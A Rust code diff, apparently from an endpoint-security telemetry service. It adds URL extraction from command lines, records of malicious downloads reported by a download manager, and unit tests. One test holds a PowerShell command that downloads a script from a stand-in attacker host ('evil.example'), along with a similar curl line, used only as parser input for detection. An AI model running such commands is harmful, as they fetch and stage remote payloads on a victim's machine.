@@ -680,7 +680,128 @@ fn json_opt_u64(v: &serde_json::Value, keys: &[&str]) -> Option<u64> {
 pub fn is_http_url(s: &str) -> bool {
     let t = s.trim();
     t.len() > 8
-        && (t[..7].eq_ignore_ascii_case("http://") || t[..8].eq_ignore_ascii_case("https://"))
+        && (t
+            .get(..7)
+            .is_some_and(|p| p.eq_ignore_ascii_case("http://"))
+            || t.get(..8)
+                .is_some_and(|p| p.eq_ignore_ascii_case("https://")))
+}
+
+/// First `http://` / `https://` token found inside free text such as a command
+/// line (quotes, whitespace and common shell punctuation end the token). `None`
+/// when the text holds no URL.
+pub fn extract_http_url(text: &str) -> Option<&str> {
+    let lower = text.to_ascii_lowercase();
+    let mut from = 0usize;
+    while let Some(rel) = lower[from..].find("http") {
+        let start = from + rel;
+        let rest = &text[start..];
+        let scheme_len = if rest
+            .get(..8)
+            .is_some_and(|p| p.eq_ignore_ascii_case("https://"))
+        {
+            8
+        } else if rest
+            .get(..7)
+            .is_some_and(|p| p.eq_ignore_ascii_case("http://"))
+        {
+            7
+        } else {
+            from = start + 4;
+            continue;
+        };
+        let token = rest
+            .split(|c: char| {
+                c.is_whitespace()
+                    || c.is_control()
+                    || matches!(c, '"' | '<' | '>' | '`' | '|' | ',' | ';' | '(' | ')' | '[' | ']' | '{' | '}')
+            })
+            .next()
+            .unwrap_or("")
+            .trim_end_matches(|c: char| matches!(c, '.' | ':' | '!' | '?' | '\'' | ')' | ']'));
+        let host_part = token[scheme_len..].split(['/', '?', '#']).next().unwrap_or("");
+        if !host_part.is_empty() && is_http_url(token) {
+            return Some(token);
+        }
+        from = start + 4;
+    }
+    None
+}
+
+/// Builds the URL-intelligence sighting for a malicious or suspicious download
+/// reported by Multron Download Manager (`report_url`): the download address
+/// linked to the file's SHA-256, name and verdict, plus the page it came from.
+/// `None` when the URL/verdict is not an acceptable external http(s) threat.
+pub fn download_report_sighting(
+    raw_url: &str,
+    page: Option<&str>,
+    sha256: &str,
+    file_name: &str,
+    verdict: &str,
+) -> Option<UrlSighting> {
+    let url: String = raw_url.trim().chars().take(2048).collect();
+    if !is_http_url(&url) || crate::liveness::is_internal_target(&url) {
+        return None;
+    }
+    let verdict = normalize_verdict(verdict);
+    if !is_threat(&verdict) {
+        return None;
+    }
+    let page = page
+        .map(str::trim)
+        .filter(|p| is_http_url(p) && !crate::liveness::is_internal_target(p))
+        .map(|p| p.chars().take(2048).collect::<String>());
+    let parsed = parse_url_parts(&url);
+    if parsed.host.is_empty() {
+        return None;
+    }
+    let sha = sha256.trim().to_ascii_lowercase();
+    let payload_sha256 = (sha.len() == 64 && sha.chars().all(|c| c.is_ascii_hexdigit()))
+        .then_some(sha);
+    let name: String = file_name.trim().chars().take(260).collect();
+    let score = if verdict == "malicious" { 95 } else { 60 };
+    let title = if verdict == "malicious" {
+        "Multron.DownloadManager.MaliciousDownload"
+    } else {
+        "Multron.DownloadManager.SuspiciousDownload"
+    };
+    let reason = if name.is_empty() {
+        format!("Multron Download Manager reported this download as {verdict}")
+    } else {
+        format!("Multron Download Manager reported the downloaded file {name} as {verdict}")
+    };
+    Some(UrlSighting {
+        url,
+        host: parsed.host.clone(),
+        scheme: parsed.scheme,
+        port: parsed.port,
+        path: parsed.path.clone(),
+        query: parsed.query,
+        is_ip: Some(parsed.is_ip),
+        verdict: verdict.clone(),
+        threat: Some(title.to_string()),
+        reason: reason.clone(),
+        score,
+        liveness: "ACTIVE".to_string(),
+        source: "multron_download_manager".to_string(),
+        machine_id: String::new(),
+        referer: page,
+        action_taken: Some("detected".to_string()),
+        file_name: (!name.is_empty()).then_some(name).or(parsed.file_name),
+        file_extension: parsed.file_extension,
+        payload_sha256,
+        payload_verdict: Some(verdict.clone()),
+        payload_threat: Some(title.to_string()),
+        payload_detections: vec![title.to_string()],
+        detections: vec![UrlDetectionDetail {
+            rule_id: "multron_download_manager".to_string(),
+            title: title.to_string(),
+            severity: verdict,
+            score,
+            details: reason,
+        }],
+        ..Default::default()
+    })
 }
 
 /// Shared URL-insight ingestion helper for `handle_edr_report` and `ingest_behavior`.
@@ -707,6 +828,12 @@ pub fn record_from_telemetry(
         .map(|s| s.trim())
         .find(|s| is_http_url(s))
         .map(str::to_string)
+        .or_else(|| {
+            candidate_urls
+                .iter()
+                .find_map(|s| extract_http_url(s))
+                .map(str::to_string)
+        })
         .or_else(|| url_from_details.filter(|u| is_http_url(u)));
 
     let Some(url) = picked_url else {
@@ -1302,6 +1429,67 @@ mod tests {
             "url-scoped rule must not block unrelated paths"
         );
         let _ = review(url, "", None, "", "");
+    }
+
+    #[test]
+    fn download_report_sighting_links_url_to_payload() {
+        let sha = "ab".repeat(32);
+        let page = "https://files.example/download";
+        let s = download_report_sighting(
+            "https://cdn.example/payload.exe",
+            Some(page),
+            &sha,
+            "payload.exe",
+            "malicious",
+        )
+        .expect("malicious download report must be accepted");
+        assert_eq!(s.source, "multron_download_manager");
+        assert_eq!(s.verdict, "malicious");
+        assert_eq!(s.payload_sha256.as_deref(), Some(sha.as_str()));
+        assert_eq!(s.file_name.as_deref(), Some("payload.exe"));
+        assert_eq!(s.referer.as_deref(), Some(page));
+        assert!(s.detections.iter().any(|d| d.rule_id == "multron_download_manager"));
+        let mut entry = UrlInsight {
+            url: s.url.clone(),
+            host: "cdn.example".into(),
+            ..Default::default()
+        };
+        merge_sighting_into(&mut entry, s, "2026-12-18T00:00:00Z".into());
+        assert_eq!(entry.payload_sha256.as_deref(), Some(sha.as_str()));
+        assert_eq!(entry.file_name.as_deref(), Some("payload.exe"));
+        assert_eq!(entry.referer.as_deref(), Some(page));
+        assert_eq!(entry.verdict, "malicious");
+        assert!(entry.sources.iter().any(|src| src == "multron_download_manager"));
+
+        // Only threats on external http(s) URLs are recorded.
+        assert!(download_report_sighting("https://x.example/a.exe", None, &sha, "a.exe", "clean").is_none());
+        assert!(download_report_sighting("ftp://x.example/a.exe", None, &sha, "a.exe", "malicious").is_none());
+        assert!(download_report_sighting("http://127.0.0.1/a.exe", None, &sha, "a.exe", "malicious").is_none());
+        assert!(download_report_sighting("http://localhost/a.exe", None, &sha, "a.exe", "malicious").is_none());
+        let suspicious = download_report_sighting("https://x.example/a.exe", None, &sha, "a.exe", "suspicious").unwrap();
+        assert_eq!(suspicious.verdict, "suspicious");
+        assert!(suspicious.payload_detections[0].contains("Suspicious"));
+    }
+
+    #[test]
+    fn extract_http_url_finds_url_inside_command_line() {
+        assert_eq!(
+            extract_http_url(r#"powershell -c "iwr https://evil.example/a.ps1 -OutFile c:\a.ps1""#),
+            Some("https://evil.example/a.ps1")
+        );
+        assert_eq!(
+            extract_http_url("curl http://x.example/dl.exe,next"),
+            Some("http://x.example/dl.exe")
+        );
+        assert_eq!(extract_http_url("not a url at all"), None);
+        assert_eq!(extract_http_url("http://"), None);
+        assert_eq!(
+            extract_http_url("open (https://example.org/page#frag)"),
+            Some("https://example.org/page#frag")
+        );
+        assert!(is_http_url("https://example.org/"));
+        assert!(!is_http_url("example.org"));
+        assert!(!is_http_url("ééééééééé"));
     }
 
     #[test]
